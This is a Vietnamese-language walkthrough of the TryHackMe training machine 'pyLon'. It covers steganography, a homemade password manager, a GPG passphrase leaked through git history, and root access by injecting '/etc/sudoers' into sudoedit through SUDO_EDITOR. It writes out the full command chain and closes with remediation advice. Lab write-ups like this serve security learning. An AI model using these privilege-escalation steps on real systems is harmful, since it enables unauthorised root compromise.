@@ -1,0 +1,190 @@
+---
+title: 'pyLon'
+description: 'Boot2root Linux: SSH key giấu trong ảnh stego, password manager tự chế, GPG key lộ qua lịch sử git, và root bằng sudoedit argument injection.'
+date: 2026-03-29
+platform: tryhackme
+room: 'pyLon'
+roomUrl: 'https://tryhackme.com/room/pylonzf'
+difficulty: medium
+tags:
+  - 'linux'
+  - 'privesc'
+  - 'steganography'
+  - 'git-leak'
+  - 'sudo'
+  - 'crypto'
+vulnClasses:
+  - 'insecure sudo configuration'
+  - 'exposed credentials in version control'
+  - 'security through obscurity'
+translation: done
+draft: false
+---
+
+## **TryHackMe: pyLon — Dấu vết stego, GPG key lộ qua git, và root bằng sudoedit**
+
+_Một walkthrough boot2root đầy đủ cho phòng "pyLon" của TryHackMe — một máy Linux giấu SSH key bên trong một tấm ảnh, khóa các bí mật thật sau một trình quản lý mật khẩu tự chế, làm lộ một GPG key qua lịch sử git, và cuối cùng trao quyền root qua một luật sudoedit cấu hình sai._
+
+> pyLon là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Toàn bộ flag, mật khẩu, private key và GPG passphrase đã được che — các giá trị hiển thị dưới dạng `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Dùng **steghide** trên tấm ảnh được cung cấp (passphrase = tên con chó của chủ nhân) → khôi phục một **SSH private key** đã được gzip/tar → đăng nhập vào **trình quản lý mật khẩu tự chế** ở cổng 222 → đọc **Flag 1** và mật khẩu SSH thật của `lone` → SSH vào với tư cách **lone** (user 1) → thư mục `.git` trong `~/pylon` lộ một **bản cũ của trình quản lý mật khẩu**; chạy lại với key sẽ kéo ra một **GPG passphrase** đã lưu → giải mã `note_from_pood.gpg` để lấy mật khẩu của **pood** (user 2) → `pood` được phép chạy `sudoedit /opt/openvpn/client.ovpn` với quyền root → lợi dụng **trình soạn thảo do người dùng kiểm soát** để mở thêm `/etc/sudoers` → cấp cho `pood` quyền sudo đầy đủ → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+Hai dịch vụ SSH cùng trả lời, đó là dấu hiệu đầu tiên cho thấy cổng 222 là đặc biệt:
+
+```text
+22/tcp   OpenSSH 7.6p1 Ubuntu   -> real shell
+222/tcp  OpenSSH 8.4            -> pyLon "password manager" (restricted app)
+```
+
+pyLon cũng gửi cho bạn một file JPEG duy nhất, `pepper_1611998632625.jpg`, làm điểm khởi đầu.
+
+### **Điểm yếu: mọi thứ ở đây đều "tự chế"**
+
+pyLon không gục vì một CVE. Nó gục vì mọi bí mật trên máy đều được bảo vệ bằng thứ gì đó do chính tác giả tự viết — một passphrase stego chỉ là tên con chó, một "khóa mã hóa" thực ra chỉ được _mã hóa dạng encode_, một password manager có bản cũ vẫn nằm trong lịch sử git, và một luật sudo tin tưởng vào trình soạn thảo của người dùng. Mỗi lớp là security through obscurity, không phải bảo mật thật, và chúng nối trơn tru từ điểm khởi đầu vô danh đến root.
+
+<Callout type="insight">
+
+Nấc thang khéo nhất là bước lên root. `sudoedit` (còn gọi `sudo -e`) vốn được cho là an toàn: nó mở file với quyền root nhưng chạy trình soạn thảo của _bạn_ với quyền của _bạn_. Vấn đề là nó đọc lệnh soạn thảo từ các biến do người dùng kiểm soát `SUDO_EDITOR`/`VISUAL`/`EDITOR` và không lọc các tham số thêm vào. Đặt một giá trị như `EDITOR="nano -- /etc/sudoers"` sẽ lén đưa **một file thứ hai** vào phiên làm việc có quyền root, nên sudoedit mở luôn `/etc/sudoers` với quyền root dù luật chỉ nêu tên `client.ovpn`.
+
+</Callout>
+
+### **Bước 1 — phá ảnh stego để lấy SSH key**
+
+Gợi ý nói chủ nhân rất yêu con chó, và file tên `pepper_*.jpg` — vậy tên con chó, cũng là passphrase của steghide, là `pepper`:
+
+```text
+steghide extract -sf pepper_1611998632625.jpg
+# passphrase: pepper  ->  wrote extracted data to "lone"
+```
+
+File `lone` trích ra là một chuỗi Base64, gỡ ra thành một SSH key:
+
+```text
+cat lone | base64 -d > lone_decoded
+file lone_decoded                       # gzip compressed data
+mv lone_decoded lone_decoded.tgz
+tar -zxvf lone_decoded.tgz              # -> lone_id
+head -1 lone_id                         # -----BEGIN OPENSSH PRIVATE KEY----- (redacted)
+```
+
+`exiftool` trên cùng tấm ảnh cũng làm lộ "scheme" để giải khóa mã hóa của trình quản lý mật khẩu — một recipe CyberChef (`To_Hex` → `To_Base85`) nhét trong thẻ XMP `Subject`.
+
+### **Bước 2 — mở khóa trình quản lý mật khẩu tự chế (Flag 1)**
+
+Key đăng nhập vào cổng 222, vốn không phải shell — đó là password manager của pyLon. Đưa cho nó khóa mã hóa đã giải sẽ mở được kho:
+
+```text
+ssh -i lone_id lone@$IP -p 222
+# Enter your encryption key: <redacted>
+# [1] Decrypt a password  ...
+```
+
+Nó lưu hai mục — mục đầu là Flag 1, mục thứ hai là mật khẩu đăng nhập thật của `lone`:
+
+```text
+FLAG 1     ->  THM{<redacted>}
+pylon.thm  ->  lone / <redacted>
+```
+
+### **Bước 3 — SSH vào với tư cách lone (user 1)**
+
+Dùng lại mật khẩu vừa khôi phục trên dịch vụ SSH thật (cổng 22):
+
+```text
+ssh lone@$IP -p 22
+lone@pylon:~$ cat user1.txt
+# THM{<redacted>}
+```
+
+### **Bước 4 — lịch sử git → một GPG key → pood (user 2)**
+
+Thư mục nhà của lone có file mã hóa `note_from_pood.gpg` mà không mật khẩu đã biết nào mở được. Nhưng dự án `~/pylon` là một git repo, và một commit cũ mang theo bản khác của trình quản lý, `pyLon_pwMan.py`:
+
+```text
+cd ~/pylon
+git log --oneline
+git checkout <initial-commit>     # restores pyLon_pwMan.py + pyLon.db
+python3 pyLon_pwMan.py
+# reuse the port-222 encryption key, then decrypt the entry:
+#   pylon.thm_gpg_key / lone_gpg_key  ->  <redacted>
+```
+
+Giá trị vừa lấy chính là GPG passphrase. Dùng nó để mở ghi chú, nơi trao luôn mật khẩu của pood:
+
+```text
+gpg note_from_pood.gpg           # passphrase: <redacted>
+cat note_from_pood
+# "... oh, by the way, my password is <redacted>"
+
+ssh pood@$IP
+pood@pylon:~$ cat user2.txt
+# THM{<redacted>}
+```
+
+### **Bước 5 — lên root bằng sudoedit argument injection**
+
+```text
+pood@pylon:~$ sudo -l
+# (root) sudoedit /opt/openvpn/client.ovpn
+```
+
+sudoedit chỉ cho phép sửa `client.ovpn` — nhưng nó khởi chạy trình soạn thảo được nêu trong biến môi trường của ta và chuyển tiếp mọi tham số thêm mà ta lén đưa vào. Trỏ trình soạn thảo sang một file thứ hai, `/etc/sudoers`, để nó cũng được mở với quyền root:
+
+```text
+export SUDO_EDITOR='nano -- /etc/sudoers'
+sudoedit /opt/openvpn/client.ovpn
+# nano now opens /etc/sudoers AS ROOT; add the line:
+#   pood ALL=(ALL:ALL) ALL
+```
+
+Sau khi pood có quyền sudo đầy đủ, leo thang và lấy root flag:
+
+```text
+sudo -i
+root@pylon:~# cat /root/root.txt
+# THM{<redacted>}
+```
+
+Máy còn giữ một `root.txt.gpg`, nhưng bản `root.txt` dạng plaintext đã nằm ngay đó một khi bạn là root. Ghi chú gốc chạy bước này bằng một `exploit.sh` nhỏ, nhưng cơ chế đúng là dòng lệnh ở trên.
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Cao — chiếm quyền root hoàn toàn.** Lỗ hổng nổi bật nhất, luật `sudoedit`, là một local privilege escalation ước tính khoảng **CVSS 3.1 7.8** (`AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H`): bất kỳ ai chạm được luật đó đều thành root. Cả chuỗi xung quanh cho thấy có quá ít thứ chặn giữa kẻ tấn công vô danh và luật đó — một passphrase stego là tên con chó, một "khóa mã hóa" đảo ngược được, một password manager được hồi sinh từ git history, và các bí mật đi theo commit history.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Siết lại luật sudo.** sudoedit editor injection là một lớp lỗi đã biết — đừng cấp `sudoedit` cho một file mà thư mục (hoặc biến môi trường soạn thảo) do người dùng quyền thấp kiểm soát. Hãy ưu tiên một wrapper hẹp, hard-code thay vì cho người dùng sửa file với quyền root.
+2. **Đừng để bí mật trong git.** GPG passphrase chỉ khôi phục được vì một bản cũ còn nằm trong commit history. Hãy xoay (rotate) mọi thứ đã từng commit và dọn lịch sử (`git filter-repo`).
+3. **Đừng tự viết crypto.** Một trình quản lý có khóa là "hex rồi Base85" và kho mở lại được bằng một chuỗi khôi phục là encode, không phải encrypt. Hãy dùng thư viện đã được kiểm chứng và một KDF thật.
+4. **Đừng dựa vào stego hay obscurity** cho vật liệu khóa; tên con chó là một bí mật dễ đoán, không phải một biện pháp kiểm soát.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **sudoedit không mặc nhiên an toàn.** Nếu người dùng kiểm soát `EDITOR`/`VISUAL`/`SUDO_EDITOR`, họ thường có thể lén đưa một file thứ hai có quyền vào phiên. Hãy coi mọi luật `sudoedit` là ứng viên lên root.
+- **git là một kho bí mật bạn đã quên.** `git log` / `git checkout` trên dự án bạn vừa đặt chân tới là chiến lợi phẩm miễn phí — bản cũ làm lộ những gì bản hiện tại giấu đi.
+- **Obscurity có thể xếp chồng, nhưng không bao giờ cộng thành bảo mật.** pyLon nối năm lớp "bảo vệ" tự chế; mỗi lớp chỉ làm chậm, không lớp nào chặn.
+- **Bí mật dùng lại là chất keo của một boot2root.** Key cổng 222 mở lại trình quản lý khôi phục từ git; mục đó chính là GPG passphrase. Khôi phục một lần, dùng lại khắp nơi.
+
+Cảm ơn bạn đã đọc. pyLon là một chuyến tham quan những gì xảy ra khi các bí mật thật được bảo vệ bằng sự khôn khéo tự chế — cho đến một dòng `sudoedit` duy nhất biến một người dùng quyền thấp thành root.
